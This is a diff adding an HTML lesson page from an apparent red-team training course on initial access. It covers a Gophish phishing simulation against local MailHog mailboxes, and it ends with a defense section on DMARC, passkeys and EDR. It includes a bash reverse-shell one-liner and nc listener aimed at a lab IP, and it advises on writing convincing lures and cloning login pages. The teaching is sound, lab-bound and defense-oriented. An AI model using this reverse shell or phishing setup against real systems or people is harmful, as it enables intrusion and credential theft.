@@ -1,0 +1,121 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Initial Access & Phishing Sims · Ethical Edge</title>
+<meta name="description" content="How red teams get the first foothold — authorized phishing simulations with Gophish and payload delivery, run entirely against your own lab mailboxes, plus the detection and the fix.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Chakra+Petch:wght@500;600;700&family=IBM+Plex+Mono:wght@400;500;600&family=IBM+Plex+Sans:wght@400;500;600;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="assets/report.css">
+</head>
+<body data-lesson="RT.4">
+<nav>
+  <div class="nav-in">
+    <a href="index.html" class="brand"><span class="mark">#</span>Ethical&nbsp;Edge</a>
+    <div class="nav-links">
+      <a href="index.html">← Course</a>
+      <a href="practice.html">The Range</a>
+      <a href="labs.html">Code Labs</a>
+      <button class="theme-btn" id="themeBtn" aria-label="Toggle theme">theme</button>
+    </div>
+  </div>
+</nav>
+
+<header class="hero">
+  <div class="wrap">
+    <div class="eyebrow">// Red Team RT.4 · Advanced · initial access</div>
+    <h1>Initial access: the first foothold</h1>
+    <p class="standfirst">Almost every real breach starts the same way — a person, not a firewall. Red teams run <em>authorized</em> phishing simulations to test whether staff and controls catch the lure. We'll stand up a full phishing-sim platform against lab mailboxes you own, measure the result, then build the defenses that stop it.</p>
+    <div class="meta"><span>⏱ ~35 min</span><span>🎣 Hands-on: Gophish campaign in the lab</span><span>🛡 Defense: gateway, MFA, training</span></div>
+  </div>
+</header>
+
+<main>
+<div class="wrap">
+
+<div class="callout"><b>🔗 Builds on:</b> the human side is <a href="https://claude.ai/artifact/35C8zLMz5ML85YRxU5soeB">Social Engineering &amp; Phishing (1.2)</a> and the real case study in the <a href="field-report.html">ShinyHunters Field Report</a>. The payload side is <a href="payloads-reverse-shells.html">Reverse Shell Payloads (P.1)</a>. This lesson wires them into an engagement.</div>
+
+<h2>What it is</h2>
+<p><strong>Initial access</strong> (ATT&amp;CK tactic TA0001) is how the adversary gets its first execution inside the target. The dominant route, year after year, is people: phishing a link to a credential-harvesting page, or an attachment that runs a payload. A red team's job is to test that route <em>safely and measurably</em> — not to actually compromise anyone, but to answer: does the email gateway block the lure? Do people click? Does MFA save the day when they hand over a password? Does the EDR catch the payload if one runs?</p>
+
+<div class="warn"><span>⚠️</span><div><b>Phishing people needs explicit sign-off.</b> In a real engagement, phishing simulations are called out specifically in the ROE (RT.2), targets are consenting employees of the client, results are reported in aggregate (never to shame an individual), and you capture the <em>minimum</em> needed to prove access. Here, every "victim" is a mailbox you created in your own lab.</div></div>
+
+<h2>The initial-access menu</h2>
+<table class="t">
+  <tr><th>Vector</th><th>How it works</th><th>What it tests</th></tr>
+  <tr><td><strong>Credential phishing</strong></td><td>Lure → fake login page → capture typed password</td><td>Email filtering, user awareness, and whether MFA blocks the stolen password</td></tr>
+  <tr><td><strong>Payload attachment/link</strong></td><td>Document or installer that runs code and calls home</td><td>Attachment sandboxing, EDR, and execution policy</td></tr>
+  <tr><td><strong>MFA fatigue / real-time relay</strong></td><td>Push-spam or a proxy that relays the MFA code live</td><td>Whether MFA is phishing-resistant (keys/passkeys) or push-based</td></tr>
+  <tr><td><strong>Exposed service</strong></td><td>Reuse a leaked credential against a VPN/portal found in OSINT</td><td>Password reuse, exposed logins, conditional access</td></tr>
+</table>
+
+<h2>Hands-on · Run a phishing simulation against your own lab</h2>
+<p><a href="https://getgophish.com/" target="_blank" rel="noopener">Gophish</a> is the standard open-source phishing-simulation platform. We run it entirely locally, sending to mailboxes you control — e.g. a <a href="https://github.com/mailhog/MailHog" target="_blank" rel="noopener">MailHog</a> test server or a couple of throwaway accounts you own.</p>
+<pre><span class="c"># 1. a local test mail sink so nothing leaves your machine</span>
+docker run -d -p 1025:1025 -p 8025:8025 mailhog/mailhog
+<span class="c">#   SMTP on 1025, web inbox on http://localhost:8025</span>
+
+<span class="c"># 2. Gophish (admin UI on :3333, phishing server on :8080)</span>
+docker run -d -p 3333:3333 -p 8080:8080 gophish/gophish
+<span class="c">#   grab the admin password from the container logs:</span>
+docker logs $(docker ps -q -f ancestor=gophish/gophish) 2&gt;&amp;1 | grep -i password</pre>
+<p>In the Gophish admin UI (<code>https://localhost:3333</code>) you build the campaign like a real one:</p>
+<ol class="chain">
+  <li><b>Sending profile</b> → point SMTP at <code>localhost:1025</code> (MailHog), so every "phish" lands in your test inbox.</li>
+  <li><b>Email template</b> → write the lure. Use what OSINT (RT.3) gave you: the real email format, a believable pretext ("IT: re-enroll your MFA by Friday").</li>
+  <li><b>Landing page</b> → a cloned login page that records whether credentials were <em>submitted</em> (in a sim, you capture the click/submit event, not real passwords for reuse).</li>
+  <li><b>Users &amp; groups</b> → your own lab mailboxes only.</li>
+  <li><b>Launch</b> → Gophish tracks opens, clicks, and submissions per recipient and charts it.</li>
+</ol>
+<p>Open MailHog at <code>localhost:8025</code>, "receive" the phish, click through, and watch the Gophish dashboard light up. That open/click/submit funnel is the exact metric a real report leads with.</p>
+
+<h3>The payload path (lab VM only, defender-aware)</h3>
+<p>The other initial-access route is an attachment that executes. We do <em>not</em> build working malware. Conceptually: a macro or script runs a one-liner that calls back to your listener — the same reverse shell decoded in <a href="payloads-reverse-shells.html">P.1</a>. In the lab you run that one-liner by hand on your own Kali/target VM to simulate "the user ran the attachment", then catch it on your listener:</p>
+<pre><span class="c"># on YOUR listener (attacker box in the lab)</span>
+nc -lvnp 4444
+
+<span class="c"># on YOUR target VM — simulating "the payload executed" (lab only)</span>
+bash -i &gt;&amp; /dev/tcp/192.168.64.10/4444 0&gt;&amp;1</pre>
+<p>That's your foothold. RT.5 turns this single connection into proper command-and-control.</p>
+
+<h2>Defense · break the initial-access chain</h2>
+<ul>
+  <li><strong>Email gateway + authentication.</strong> SPF, DKIM and DMARC (set <code>p=reject</code>) stop lookalike spoofing; sandboxing detonates attachments before delivery.</li>
+  <li><strong>Phishing-resistant MFA.</strong> This is the big one. Passkeys / FIDO2 security keys can't be relayed or fatigue-spammed the way push and OTP can — the stolen password becomes useless.</li>
+  <li><strong>Least privilege + conditional access.</strong> One clicked link shouldn't reach anything important; require managed devices and block legacy auth.</li>
+  <li><strong>Training that teaches, not shames.</strong> Report-phish buttons, and simulations whose result is coaching, not a name-and-blame list.</li>
+  <li><strong>EDR + execution policy</strong> to catch and block the payload if someone does run it.</li>
+</ul>
+<div class="callout"><span>🛡</span><div><b>The metric that matters most isn't click rate.</b> People will always click sometimes. The real question your sim answers is: <em>when someone clicks and submits a password, does anything bad actually happen?</em> With phishing-resistant MFA and least privilege, the answer is "no" — and that's a far more durable defense than hoping nobody ever clicks.</div></div>
+
+<h2>Real-world scenario</h2>
+<p>Scope allows a phishing sim against 50 consenting staff. Your OSINT gave you the email format and an "IT help desk" pretext. You send an MFA re-enrollment lure from a lookalike domain. Within an hour: 40% opened, 18% clicked, 9% submitted a password to your capture page. In a weak shop that's game over. But this client rolled out passkeys last quarter — so even the users who "handed over" their password couldn't actually be logged in, because there was no phishable second factor. Your report leads with that win, names the gateway gap that let the lure through, and recommends finishing the passkey rollout for the last two departments. Nobody gets shamed; the control that worked gets the credit.</p>
+
+<h2>Quick check</h2>
+<details class="q"><summary>1. Why is initial access usually about people, not servers?</summary><p>Phishing a person is cheaper and more reliable than finding a server-side exploit. It's the top initial-access vector in real breaches year after year, which is why red teams test it directly.</p></details>
+<details class="q"><summary>2. In a phishing simulation, why not reuse the captured passwords to log in for real?</summary><p>You capture the minimum needed to prove the finding (that someone submitted credentials). Actually reusing them exceeds what's required, risks real harm, and the ROE forbids it. Results are reported in aggregate.</p></details>
+<details class="q"><summary>3. Why does phishing-resistant MFA matter more than click rate?</summary><p>People will always click sometimes. Passkeys/FIDO2 can't be relayed or fatigue-spammed, so a stolen password alone can't log in — it neutralizes the whole credential-phishing route regardless of who clicks.</p></details>
+<details class="q"><summary>Challenge</summary><p>Run a Gophish campaign to three lab mailboxes with two different pretexts. Record the open/click/submit funnel for each, and write one sentence on which pretext worked and why.</p></details>
+
+<h2>Sources</h2>
+<ul class="src">
+  <li><a href="https://getgophish.com/" target="_blank" rel="noopener">Gophish phishing-simulation framework</a> · <a href="https://github.com/mailhog/MailHog" target="_blank" rel="noopener">MailHog local test inbox</a></li>
+  <li><a href="https://attack.mitre.org/tactics/TA0001/" target="_blank" rel="noopener">MITRE ATT&amp;CK: Initial Access (TA0001)</a></li>
+  <li><a href="https://fidoalliance.org/passkeys/" target="_blank" rel="noopener">FIDO Alliance: passkeys (phishing-resistant MFA)</a></li>
+</ul>
+
+<div class="backlinks">
+  <a href="redteam-osint.html">← OSINT & profiling</a>
+  <a href="redteam-c2.html">Next: Command & control →</a>
+</div>
+
+</div>
+</main>
+<footer><div>Red Team RT.4 · part of the <a href="index.html">Ethical Edge</a> course.</div></footer>
+<script src="assets/theme.js"></script>
+<script src="assets/progress.js"></script>
+<script src="assets/course.js"></script>
+</body>
+</html>
